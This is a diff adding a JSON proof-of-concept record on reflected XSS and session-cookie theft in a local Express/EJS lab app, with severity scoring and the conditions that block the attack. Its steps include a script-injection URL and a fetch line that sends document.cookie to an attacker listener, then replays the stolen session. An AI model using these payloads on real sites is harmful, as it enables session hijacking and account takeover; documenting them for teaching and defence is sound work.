@@ -1,0 +1,139 @@
+{
+  "title": "Session Hijacking via Reflected XSS and Cookie Theft on Node.js Express Server",
+  "app": "Cookie-Session web application",
+  "version": "All versions using cookie-session with `httpOnly: false`",
+  "platform": [
+    "Web"
+  ],
+  "arch": [],
+  "vulnType": [
+    "Reflected XSS",
+    "Session Hijacking",
+    "Cookie Theft"
+  ],
+  "attackVector": "Client-side reflected XSS via unsanitized query parameter — GET / with `message` param, then cookie ",
+  "chainStage": [
+    "Initial Access"
+  ],
+  "outcome": [
+    "Session Hijacking",
+    "Data Exposure"
+  ],
+  "outcomeDetail": "Attacker obtains the admin's session cookie and replays it to fully hijack the authenticated session, gaining unauthorized access to `/dashboard` without ever knowing the admin's password.",
+  "severity": "High",
+  "executiveSummary": "An EJS-rendered Node.js/Express app reflects a query parameter unsanitized (`<%- message %>`) and sets its session cookie without `httpOnly`, letting an attacker inject a script that reads `document.cookie` and exfiltrates it to an attacker-controlled server — allowing the stolen admin session to be replayed to hijack the account without ever knowing the password.",
+  "description": "Root cause: reflected XSS from unsanitized output (`<%- message %>` instead of the auto-escaping `<%= message %>`) combined with an insecure cookie configuration (`httpOnly: false`) that lets JavaScript read the session cookie (OWASP A1:2021 - Broken Access Control / A3:2021 - Injection). XSS has been a critical, heavily-abused web vulnerability class for decades, especially for session theft and phishing, and remains highly prevalent in legacy apps or misconfigured modern frameworks. It is common in phishing and session-hijacking campaigns, bypassing authentication, escalating privileges, and exposing sensitive data in ways that can violate GDPR, HIPAA, or PCI-DSS. The secondary vector is social engineering — convincing the admin to click the crafted link; privilege escalation comes from reusing the stolen session to impersonate the authenticated admin, with no persistence mechanism in this PoC (though captured cookies could be stored for later use), and evasion is minimal, relying on loading the payload from an external script source to slip past naive filters. Exploitability is scored 9/10, attack complexity Low, likelihood High given how easy the attack is to automate or script. Known usage includes session-hijacking toolkits and malware; it is a generic, widely-known technique rather than attributed to a specific group, and has remained active since the early 2000s due to persistently poor cookie and output-escaping configurations.",
+  "prerequisites": [
+    "Victim (an authenticated admin) must be logged in and click the malicious link while their session is active",
+    "The application must reflect user input unsanitized (`<%- message %>`) with the session cookie readable by JavaScript (`httpOnly: false`)",
+    "Basic JavaScript/Express knowledge and the ability to host an attacker-controlled server to receive the exfiltrated cookie"
+  ],
+  "disclosure": "public",
+  "cve": "",
+  "advisory": "",
+  "licence": "Educational Use Only",
+  "testEnvironment": "Victim server: Node.js + Express + EJS + cookie-session running on `localhost:3000`, rendering `<%- message %>` unsanitized. Attacker server: a custom Node.js listener on `localhost:5000` that receives and logs the exfiltrated cookie.",
+  "setupInstructions": "Start the victim Express server on `localhost:3000` and the attacker's Node.js listener on `localhost:5000`, then have the admin log in at `http://localhost:3000/`.",
+  "steps": [
+    {
+      "num": "01",
+      "title": "Deliver the XSS payload",
+      "action": "Send the admin a malicious URL: `http://localhost:3000/?message=<script src=\"http://localhost:5000/stealer.js\"></script>`",
+      "expected": "The victim server reflects the payload unsanitized into the rendered page"
+    },
+    {
+      "num": "02",
+      "title": "Exfiltrate the session cookie",
+      "action": "When the admin opens the link, the injected script runs `fetch(\"http://localhost:5000/steal?cookie=\" + document.cookie)`, sending the session cookie to the attacker's server.",
+      "expected": "The attacker's server logs the captured cookie, e.g. `session=eyJ1c2VybmFtZSI6ImFkbWluIn0=...`"
+    },
+    {
+      "num": "03",
+      "title": "Replay the stolen session",
+      "action": "Set the stolen cookie value in the attacker's browser and navigate to `http://localhost:3000/dashboard`.",
+      "expected": "The attacker gains access to the admin dashboard without ever knowing the admin's password"
+    }
+  ],
+  "successIndicator": "The attacker receives the admin's session cookie on their server and can reuse it to load `/dashboard` as the admin.",
+  "knownFailureModes": "Fails if the session cookie is set `httpOnly`, if the output is HTML-escaped with `<%= message %>` instead of `<%- message %>`, or if a Content-Security-Policy blocks loading external scripts.",
+  "videoUrl": "",
+  "videoDescription": "",
+  "videoTimestamps": [],
+  "screenshots": [],
+  "files": [],
+  "resources": [
+    {
+      "type": "docs",
+      "label": "OWASP XSS Prevention Cheat Sheet",
+      "url": "https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html",
+      "authors": "",
+      "venue": "",
+      "site": "",
+      "commitHash": "",
+      "directPoc": false,
+      "speaker": "",
+      "conference": "",
+      "slidesUrl": "",
+      "creditedUser": "",
+      "creditedExploit": "",
+      "version": "",
+      "specificUsage": "",
+      "howUsed": "",
+      "whatLearnt": "",
+      "relevance": "",
+      "name": "",
+      "content": ""
+    },
+    {
+      "type": "docs",
+      "label": "cookie-session (npm)",
+      "url": "https://www.npmjs.com/package/cookie-session",
+      "authors": "",
+      "venue": "",
+      "site": "",
+      "commitHash": "",
+      "directPoc": false,
+      "speaker": "",
+      "conference": "",
+      "slidesUrl": "",
+      "creditedUser": "",
+      "creditedExploit": "",
+      "version": "",
+      "specificUsage": "",
+      "howUsed": "",
+      "whatLearnt": "",
+      "relevance": "",
+      "name": "",
+      "content": ""
+    },
+    {
+      "type": "docs",
+      "label": "PayloadsAllTheThings",
+      "url": "https://github.com/swisskyrepo/PayloadsAllTheThings",
+      "authors": "",
+      "venue": "",
+      "site": "",
+      "commitHash": "",
+      "directPoc": false,
+      "speaker": "",
+      "conference": "",
+      "slidesUrl": "",
+      "creditedUser": "",
+      "creditedExploit": "",
+      "version": "",
+      "specificUsage": "",
+      "howUsed": "",
+      "whatLearnt": "",
+      "relevance": "",
+      "name": "",
+      "content": ""
+    }
+  ],
+  "reviewedBy": "6abbf1c3ff5a4c584ad7d206",
+  "reviewedAt": "2026-12-21T14:57:15.812Z",
+  "status": "published",
+  "dcApproved": false,
+  "adminNote": "",
+  "vendorNotes": "",
+  "authorUsername": "AdminGhost"
+}
